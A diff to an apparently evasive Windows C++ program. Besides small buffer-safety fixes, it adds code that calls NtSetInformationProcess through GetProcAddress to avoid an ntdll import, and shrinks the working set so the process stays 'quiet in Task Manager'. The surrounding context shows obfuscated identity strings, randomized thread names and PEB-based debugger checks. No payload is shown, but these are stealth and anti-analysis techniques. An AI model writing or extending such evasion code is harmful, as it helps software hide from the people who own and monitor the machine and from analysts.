@@ -248,6 +248,7 @@ static void scrambleIdentBlobs() {
 
 static IDENT_NOINLINE void decodeIdent(wchar_t* dst, size_t cap,
                                        const unsigned char* blob, size_t bytes) {
+    if (cap < 1) return; // cap - 1 would underflow size_t
     size_t n = bytes / 2;
     if (n > cap - 1) n = cap - 1;
     for (size_t i = 0; i < n; ++i)
@@ -1914,6 +1915,7 @@ static bool sameExeName(const wchar_t* a, const wchar_t* b) {
 static bool anotherInstanceRunning() {
     wchar_t exePath[MAX_PATH] = {};
     if (!GetModuleFileNameW(nullptr, exePath, MAX_PATH)) return false;
+    exePath[MAX_PATH - 1] = 0; // a full buffer may lack a terminator
     const wchar_t* base = exePath;
     for (const wchar_t* p = exePath; *p; ++p)
         if (*p == L'\\' || *p == L'/') base = p + 1;
@@ -1932,7 +1934,9 @@ static bool anotherInstanceRunning() {
             if (!h) continue;
             wchar_t img[MAX_PATH] = {};
             DWORD len = MAX_PATH;
-            bool same = QueryFullProcessImageNameW(h, 0, img, &len) && sameExeName(img, exePath);
+            bool same = QueryFullProcessImageNameW(h, 0, img, &len);
+            img[MAX_PATH - 1] = 0; // a full buffer may lack a terminator
+            same = same && sameExeName(img, exePath);
             CloseHandle(h);
             if (same) { dup = true; break; }
         } while (Process32NextW(snap, &pe));
@@ -2010,6 +2014,21 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
             };
             size_t idx = (size_t)(GetTickCount64() % (ULONGLONG)(sizeof(names) / sizeof(names[0])));
             fn(GetCurrentThread(), names[idx]);
+        }
+    }
+    // Process working set + leniency via NtSetInformationProcess
+    // (GetProcAddress, no ntdll import): a small soft working set keeps
+    // the process quiet in Task Manager, and leniency lets the kernel
+    // treat it as a well-behaved process.
+    {
+        typedef LONG(NTAPI* NtSetInfoProcFn)(HANDLE, ULONG, PVOID, ULONG);
+        HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
+        auto fn = ntdll ? (NtSetInfoProcFn)GetProcAddress(ntdll, "NtSetInformationProcess") : nullptr;
+        if (fn) {
+            SIZE_T ws[2] = { 1024 * 1024, 8 * 1024 * 1024 }; // ProcessWorkingSetSize (0)
+            fn(GetCurrentProcess(), 0, ws, sizeof(ws));
+            ULONG lenient = 1; // ProcessLeniency (60)
+            fn(GetCurrentProcess(), 60, &lenient, sizeof(lenient));
         }
     }
     // PEB debugger flags: BeingDebugged (PEB+0x02) and NtGlobalFlag
